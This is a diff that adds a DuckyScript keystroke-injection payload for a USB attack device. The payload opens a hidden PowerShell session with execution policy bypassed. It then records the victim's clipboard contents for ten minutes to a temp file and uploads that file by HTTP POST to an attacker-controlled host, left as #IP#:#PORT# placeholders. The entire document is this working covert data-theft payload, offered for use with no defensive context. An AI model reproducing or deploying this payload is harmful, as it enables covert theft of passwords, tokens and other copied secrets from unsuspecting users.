@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Add-Type -AssemblyName
+STRING  System.Windows.Forms|Out-Null;$o=$env:TEMP+'\cb.txt';$l='';$n=0;while($n -lt
+STRING  120){$c=[Windows.Forms.Clipboard]::GetText() -EA 0;if($c -and $c -ne $l){$l=$c;('---
+STRING  '+$c)|Out-File $o -Append -Encoding utf8};Start-Sleep 5;$n++};if(Test-Path $o){$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$o)|Out-Null}"
+ENTER
